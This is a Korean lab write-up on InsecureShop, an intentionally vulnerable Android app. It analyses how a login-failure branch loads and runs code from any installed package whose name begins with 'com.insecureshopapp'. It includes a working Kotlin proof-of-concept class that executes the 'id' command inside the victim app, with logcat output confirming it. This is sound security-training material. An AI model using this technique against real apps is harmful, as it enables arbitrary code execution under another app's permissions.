@@ -1,0 +1,290 @@
+# [InsecureShop] 4. Arbitrary Code Execution (임의 코드 실행)
+
+- **작성자:** 
+- **취약점 유형:** Arbitrary Code Execution (CWE-470)
+- **사용 도구:** JADX / ADB / Android Studio
+
+---
+
+## 1. Description (문제 개요)
+
+> Arbitrary Code Execution via third-party package contexts.
+서드파티 패키지의 Context를 통해 공격자가 임의의 코드를 실행할 수 있다.
+> 
+
+## 2. 분석 및 풀이 과정
+
+### 서드파티 패키지 컨텍스트 분석
+
+> 
+> 
+> - 서드파티 패키지? Context?
+>     - **서드파티 패키지?**
+>         
+>         먼저 Package는 `package="com.insecureshop"` 이거를 말함
+>         (앱을 구분하는 고유 이름)
+>         
+>         내 앱 개발자가 직접 만든 것이 아닌 외부의 것이라고 생각하셈
+>         
+>         그래서 지금으로 치면 InsecureShop 외부의 다른 앱 패키지라고 생각하면 된다.
+>         
+>     - **Context?**
+>         
+>         Android 앱이 리소스, 저장소, 시스템 기능 등에 접근할 수 있도록 여러 메서드를 제공하는 객체
+>         → 앱 코드가 어떤 앱의 리소스나 저장 공간을 상요하고 어떤 기능에 접근하는지 알려줘서 필용함
+>         
+>         ex) 앱이 안드로이드 시스템에 기능 요청할 때 사용하는 연결 창구 같은거임
+>         
+>         문자열, 이미지 리소스, 앱 전용 디렉터리, 시스템 서비스, 다른 액티비티 등을 사용할 때 Context가 사용될 수 있음
+>         
+
+![image.png](images/image.png)
+
+먼저 안드로이드에서의 서드파티 패키지 컨텍스트가 뭔지 잘 몰라서 구글링을 했더니 [Android Devolper](https://developer.android.com/reference/android/content/Context#CONTEXT_INCLUDE_CODE) 문서가 있어서 해당 문서를 참조함
+
+![image.png](images/image_1.png)
+
+- `CONTEXT_INCLUDE_CODE`는 `0x01` 이고, 쉽게 말해 해당 패키지의 코드를 로드할 수 있는 것
+- `CONTEXT_IGNORE_SECURITY`는 `0x02` 이고, 이 Context를 로드할 때 보안 제한을 무시하도록 요청함
+
+그리고 공통적으로 `createPackageContext()` 플래그를 사용하는 것을 알 수 있음
+
+이를 통해서 해당 문제는 `createPackageContext()` 플래그를 찾아야 함을 알 수 있음
+
+따라서 해당 플래그를 검색
+
+![image.png](images/image_2.png)
+
+해당 플래그를 검색하니 `LoginActivity`로 들어가짐을 확인할 수 있고, 자세한 코드는 아래와 같다
+
+### LoginActivity
+
+```java
+for (PackageInfo info : getPackageManager().getInstalledPackages(0)) {
+    String packageName = info.packageName;
+    Intrinsics.checkExpressionValueIsNotNull(packageName, "packageName");
+    if (StringsKt.startsWith$default(packageName, "com.insecureshopapp", false, 2, (Object) null)) {
+        try {
+            Context packageContext = createPackageContext(packageName, 3);
+            Intrinsics.checkExpressionValueIsNotNull(packageContext, "packageContext");
+            Object value = packageContext.getClassLoader().loadClass("com.insecureshopapp.MainInterface").getMethod("getInstance", Context.class).invoke(null, this);
+            Intrinsics.checkExpressionValueIsNotNull(value, "packageContext.classLoad…      .invoke(null, this)");
+            Log.d("object_value", value.toString());
+        } catch (Exception e) {
+            throw new RuntimeException(e);
+        }
+    }
+}
+Toast.makeText(getApplicationContext(), "Invalid username and password", 1).show();
+```
+
+해당 for문은 먼저 `LoginActivity()`의 `onLogin` 메서드를 확인하면 알 수 있듯이 **로그인이 실패했을 때**의 코드임
+
+- **`for (PackageInfo info : getPackageManager().getInstalledPackages(0)) {`**
+    
+    Android에서 현재 앱의 packageManager 객체를 가져와서(`getPackageManager()`), (PackageManager? 설치된 패키지 정보를 조회할 수 있게 해주는 관리자 객체)
+    
+    앞에서 얻은 `packageManger`에게 설치된 패키지 정보 목록을 요청함. 이때 `0`은 상세정보 필요 없다는 말임(`getInstalledPackages(0)`)
+    
+    그리고 for문으로 해당 목록을 처음부터 끝까지 검사(반복)함
+    
+    예들 들어 설치된 패키지 목록이 다음과 같다면,
+    
+    ```
+    [
+        Chrome의 PackageInfo,
+        YouTube의 PackageInfo,
+        InsecureShop의 PackageInfo
+    ]
+    
+    1번째 반복: info = Chrome의 PackageInfo
+    2번째 반복: info = YouTube의 PackageInfo
+    3번째 반복: info = InsecureShop의 PackageInfo
+    ```
+    
+    이런 식으로 됨. 쉽게 말해서 패키지 목록 있는거 하나씩 꺼내서 info에 넣는다 생각하면 됨
+    
+- **`String packageName = info.packageName;`**
+    
+    아까 위에서 info에 들어간 packageName → `packageName`에 저장
+    
+- **`Intrinsics.checkExpressionValueIsNotNull(packageName, "packageName");`**
+    
+    packageName 값 없으면 예외 발생
+    
+- **`if (StringsKt.startsWith$default(packageName, "com.insecureshopapp", false, 2, (Object) null)) {`**
+    
+    packageName(패키지명)이 `com.insecureshopapp` 으로 시작하는지 확인하는 코드임. 
+    이때 false = 대소문자 구분 O, 뒷 부분은 Kotlin의 기본 인자 처리를 위한거라 지금 코드 해석에는 신경 안써도 됨
+    
+    하지만 이 코드는 취약한 부분이 있는데 해당 문자열로 시작하는지만 검사함. 따라서 다음과 같은 패키지명도 다 조건이 만족함
+    
+    ```
+    com.insecureshopapp
+    → 통과
+    com.insecureshopapp.demo
+    → 통과
+    com.insecureshopapp.attacker
+    → 통과
+    com.insecureshopapplication
+    → 통과
+    com.example.insecureshopapp
+    → 통과 X
+    ```
+    
+    이후 해당 검사 조건이 만족할 경우 `try { }` 코드 실행
+    
+
+- **`Context packageContext = createPackageContext(packageName, 3);`**
+    
+    아까 처음 검색할 때 봤던 createPackagecontext임. 
+    해당 플래그는 기본 구조는 `createPackageContext(String packageName, int flags)`는 지정한 패키지에 접근하기 위한 `Context` 객체를 생성함
+    `packageName`에는 현재 `for`문에서 검사 중이고, `"com.insecureshopapp"`으로 시작한다는 조건을 통과한 패키지 이름이 들어감
+    
+    두 번째 인자인 `3`은 다음 플래그들을 비트 OR 연산한 값
+    
+    아까 `CONTEXT_INCLUDE_CODE`는 `0x01` 이고, 쉽게 말해 해당 패키지의 코드를 로드할 수 있는 것. 
+             `CONTEXT_IGNORE_SECURITY`는 `0x02` 이고, 이 Context를 로드할 때 보안 제한을 무시하도록 요청함
+    
+    해당 부분의 두 플래그를 합한 값임. `1 | 2 == 3` (01 | 10 → 11 연산 생각하면 됨)
+    
+    ```
+    Context.CONTEXT_INCLUDE_CODE     // 0x01
+    Context.CONTEXT_IGNORE_SECURITY  // 0x02
+    ---
+    01
+    10
+    ── OR
+    11  → 10진수 3
+    ```
+    
+    따라서 조건을 통과한 외부 패키지의 코드를 로드할 수 있도록 포함하고(0x01), 관련 보안 제한을 무시하도록 요청(0x02하여 그 패키지에 접근할 수 있는 Context를 생성함
+    
+    그리고 그 결과를 `packageContext`에 저장. 이때 코드 자체가 저장이 되는 것은 아니고 접근이 가능함 
+    
+- **`Object value = packageContext.getClassLoader().loadClass("com.insecureshopapp.MainInterface").getMethod("getInstance", Context.class).invoke(null, this);`**
+    1. 위에서의 `packageContext`가 `ClassLoader`(외부 APK 클래스를 불러올 수 있음)를 가져옴
+    2. 그 외부 apk에서 `com.insecureshopapp.MainInterface`라는 클래스를 찾아서 로드함
+        
+        이때는 현재 패키지가 `com.insecureshop.POC` 이렇게 되어도 전체 이름은 여전히 `com.insecureshopapp.MainInterface`임
+        
+    3. 2번에서 로드한 `com.insecureshopapp.MainInterface` 클래스에서 뒷 구문 조건의 메서드를 받음
+        
+        메서드 이름이 `getInstance`. 
+        `Context.class`는 실제 Context 값이 아니라, <u>찾는 메서드의 매개변수 타입</u>임
+        
+    4. 그러고 찾은 `getInstance(Context)` 메서드를 실행 
+        - `null`: 메서드를 호출할 대상 객체. 이 코드는 `static` 메서드 호출을 기대하는 형태
+            
+            null → static 메서드이므로 실행할 객체가 따로 필요 없음
+            
+        - `this`: `getInstance()`에 전달할 실제 인자. 현재 `LoginActivity` 객체임
+        
+        따라서 외부 앱에서 찾은 `getInstance` 함수를 실행하면서, 현재 로그인 화면(`LoginActivity`)을 그 함수에 넘겨줌
+        
+    5. 변환 타입을 잘 모르니 `Object` 객체로 받아 **value**에 저장
+
+- **`Log.d("object_value", value.toString());`**
+    
+    `value` 객체를 문자열 형태로 변환한 뒤, `"object_value"`라는 태그로 디버그 로그에 출력
+    
+    ```
+    예를 들어 value.toString()의 결과가 "Login Success"라면 로그값
+    D/object_value: Login Success
+    ```
+    
+- **`catch (Exception e) { throw new RuntimeException(e);`**
+    
+    try 구문 진행하면서 발생한 기존 예외 `e`들을 다시 새로운 RuntimeException에 집어 넣음 
+    
+
+- **`Toast.makeText(getApplicationContext(), "Invalid username and password", 1).show();`**
+    
+    Toast? 먹는 토스트 아니고 Android 앱 화면에 잠깐 나타났다가 사라지는 기능
+    
+    쉽게 말해 로그인에 실패하면 지금 실행 중인 앱에서(`getApplicationContext()`) “Invalid username and password” 문구를 좀 길게 띄워서(1) 보여줘라
+    
+
+**취약한 부분들**은 다음과 같음
+
+1. 패키지명이 완전 일치가 아닌 `startsWith()` 계산 → `com.insecureshppapp.example`이 가능
+2. 대상 패키지의 코드를 포함하고 보안 제한을 무시하는 Context를 생성
+3. 이 앱이 찾는 클래스 이름은 `com.insecureshopapp.MainInterface` 로 고정임
+4. 또한 앱이 찾는 메서드 규격도 그대로 나와있음
+    
+    `getMethod("getInstance", Context.class).invoke(null, this);`
+    
+    메서드 이름은 getInstance. 
+    매개변수는 android.content.context (Why? 코드 위에 `import android.content.Context;` 되어있어서 해당 코드의 `Context.class`= `androd.content.Context.class`임)
+    getMethod → public (Why? Java에서 `getMethod()`가 public 메서드만 찾도록 정의되어 있음
+    null → static (`null`은 객체가 없다고 전달하는 것, `static`은 원래 객체가 필요 없는 메서드라는 뜻)
+    
+
+해당 취약한 부분들을 토대로 ex 앱 제작
+
+### Exploit
+
+Android Studio에서 앱 제작. 
+
+앱의 패키지명은 `com.insecureshopapp.poc`,이 패키지명은 InsecureShop의 `startsWith("com.insecureshopapp")` 검사를 통과함
+
+`MainActivity.kt`는 앱 설치를 확인하는 화면. 실제로 InsecureShop이 불러와 실행하는 코드는 별도로 만든 `com.insecureshopapp.MainInterface`에 작성함
+
+```kotlin
+package com.insecureshopapp
+
+import android.content.Context
+import android.util.Log
+import android.widget.Toast
+
+object MainInterface {
+    @JvmStatic
+    fun getInstance(context: Context): String {
+        val result = try {
+            val process = ProcessBuilder("id").redirectErrorStream(true).start()
+            val output = process.inputStream.bufferedReader()
+                .use { it.readText().trim() }
+            val exitCode = process.waitFor()
+            "${context.packageName}: id -> $output (exit=$exitCode)"
+        } catch (error: Exception) {
+            Log.e("INSECURE04_POC", "id 실행 실패", error)
+            "${context.packageName}: id 실행 실패: ${error.message}"
+        }
+
+        Log.e("INSECURE04_POC", result)
+        Toast.makeText(context, result, Toast.LENGTH_LONG).show()
+        return result
+    }
+}
+```
+
+메서드 안에서는 Android의 `id` 명령을 실행하고 그 결과를 로그로 남김
+
+PoC 앱을 빌드해 InsecureShop과 같은 기기에 설치한 뒤, InsecureShop에서 아이디 `wronguser`, 비밀번호 `wrongpass`로 로그인함. 
+로그인 실패 분기에서 PoC 메서드가 호출되는지 logcat으로 확인
+
+![image.png](images/image_3.png)
+
+`10-22 15:20:51.510  6687  6687 E INSECURE04_POC: com.insecureshop: id -> uid=10066(u0_a66) gid=10066(u0_a66) groups=10066(u0_a66),3003(inet),9997(everybody),20066(u0_a66_cache),50066(all_a66) (exit=0)`
+
+id 명령어가 실행된 것을 확인할 수 있음
+
+![image.png](images/image_4.png)
+
+확인해보면 id가 일치하는 것을 확인할 수 있음
+
+## 3. Impact (파급효과)
+
+**실제로 가능한 것**
+
+- ACE, 공격 앱의 `id` 명령이 InsecureShop 프로세스에서 실행됨
+- 설치된 외부 앱이 InsecureShop 권한으로 임의 코드를 실행할 수 있음을 확인함
+
+**추가로 가능할 수 있는 것**
+
+- InsecureShop 내부 파일이나 로그인 정보 접근 및 변조
+
+## 4. 회고
+
+- `createPackageContext()`외부 APK의 코드를 불러오는 과정.
+- **OWASP Mobile Top 10 (2024): M4: Insufficient Input/Output Validation**
